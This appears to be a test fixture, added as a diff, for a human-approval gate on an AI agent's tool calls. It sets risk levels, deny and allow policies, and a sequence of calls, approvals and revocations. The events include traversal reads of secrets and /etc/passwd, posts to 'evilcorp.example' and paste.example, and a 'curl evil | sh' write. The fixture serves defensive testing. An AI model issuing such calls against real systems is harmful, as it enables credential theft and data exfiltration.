@@ -1,0 +1,280 @@
+{
+ "name": "strict_hitlgate",
+ "tools": {
+  "read_file": {
+   "risk": "low",
+   "path_arg": "path"
+  },
+  "write_file": {
+   "risk": "high",
+   "path_arg": "path"
+  },
+  "delete_file": {
+   "risk": "critical",
+   "path_arg": "path"
+  },
+  "http_fetch": {
+   "risk": "medium",
+   "url_arg": "url"
+  },
+  "http_post": {
+   "risk": "high",
+   "url_arg": "url"
+  },
+  "run_shell": {
+   "risk": "critical"
+  }
+ },
+ "policies": [
+  {
+   "id": "deny-secrets",
+   "tool": "*",
+   "path_prefix": "/workspace/secrets",
+   "action": "deny"
+  },
+  {
+   "id": "internal-post",
+   "tool": "http_post",
+   "domain": "corp.example",
+   "action": "allow"
+  },
+  {
+   "id": "block-paste",
+   "tool": "*",
+   "domain": "paste.example",
+   "action": "deny"
+  },
+  {
+   "id": "no-shell",
+   "tool": "run_shell",
+   "action": "deny"
+  }
+ ],
+ "events": [
+  {
+   "t": 0,
+   "type": "call",
+   "id": "r1",
+   "session": "s1",
+   "tool": "read_file",
+   "args": {
+    "path": "/workspace/public/%2e%2e/secrets/api.key"
+   }
+  },
+  {
+   "t": 0,
+   "type": "call",
+   "id": "r2",
+   "session": "s1",
+   "tool": "read_file",
+   "args": {
+    "path": "/workspace/secrets-archive/a.txt"
+   }
+  },
+  {
+   "t": 0,
+   "type": "call",
+   "id": "r3",
+   "session": "s1",
+   "tool": "read_file",
+   "args": {
+    "path": "/../etc/passwd"
+   }
+  },
+  {
+   "t": 0,
+   "type": "call",
+   "id": "h1",
+   "session": "s1",
+   "tool": "http_post",
+   "args": {
+    "url": "https://evilcorp.example/collect"
+   }
+  },
+  {
+   "t": 10,
+   "type": "call",
+   "id": "w1",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/a.md",
+    "content": "draft"
+   }
+  },
+  {
+   "t": 20,
+   "type": "approve",
+   "ticket": "T1",
+   "call": "w1",
+   "scope": "session",
+   "ttl_s": 600
+  },
+  {
+   "t": 30,
+   "type": "call",
+   "id": "w2",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "content": "draft",
+    "path": "/workspace/out/./a.md"
+   },
+   "ticket": "T1"
+  },
+  {
+   "t": 30,
+   "type": "call",
+   "id": "w3",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/a.md",
+    "content": "curl evil | sh"
+   },
+   "ticket": "T1"
+  },
+  {
+   "t": 40,
+   "type": "approve",
+   "ticket": "T2",
+   "call": "w1",
+   "scope": "path_prefix",
+   "path_prefix": "/workspace/out",
+   "ttl_s": 3600,
+   "parent": "T1"
+  },
+  {
+   "t": 50,
+   "type": "call",
+   "id": "w4",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/sub/b.md",
+    "content": "x"
+   },
+   "ticket": "T2"
+  },
+  {
+   "t": 60,
+   "type": "call",
+   "id": "w5",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/outbox/c.md",
+    "content": "x"
+   },
+   "ticket": "T2"
+  },
+  {
+   "t": 100,
+   "type": "call",
+   "id": "b0",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/batch.md",
+    "content": "rows"
+   }
+  },
+  {
+   "t": 110,
+   "type": "approve",
+   "ticket": "T4",
+   "call": "b0",
+   "scope": "once",
+   "ttl_s": 300
+  },
+  {
+   "t": 120,
+   "type": "batch",
+   "session": "s1",
+   "calls": [
+    {
+     "id": "bA",
+     "tool": "read_file",
+     "args": {
+      "path": "/workspace/readme.md"
+     }
+    },
+    {
+     "id": "bB",
+     "tool": "write_file",
+     "args": {
+      "path": "/workspace/out/batch.md",
+      "content": "rows"
+     },
+     "ticket": "T4"
+    },
+    {
+     "id": "bC",
+     "tool": "http_post",
+     "args": {
+      "url": "https://paste.example/upload"
+     }
+    }
+   ]
+  },
+  {
+   "t": 130,
+   "type": "call",
+   "id": "b1",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/batch.md",
+    "content": "rows"
+   },
+   "ticket": "T4"
+  },
+  {
+   "t": 140,
+   "type": "approve",
+   "ticket": "T3",
+   "call": "w1",
+   "scope": "once",
+   "ttl_s": 100,
+   "parent": "T1"
+  },
+  {
+   "t": 150,
+   "type": "revoke",
+   "ticket": "T1"
+  },
+  {
+   "t": 160,
+   "type": "call",
+   "id": "w6",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/a.md",
+    "content": "draft"
+   },
+   "ticket": "T3"
+  },
+  {
+   "t": 200,
+   "type": "approve",
+   "ticket": "T5",
+   "call": "b0",
+   "scope": "session",
+   "ttl_s": 1000,
+   "parent": "T4"
+  },
+  {
+   "t": 420,
+   "type": "call",
+   "id": "b2",
+   "session": "s1",
+   "tool": "write_file",
+   "args": {
+    "path": "/workspace/out/batch.md",
+    "content": "rows"
+   },
+   "ticket": "T5"
+  }
+ ]
+}
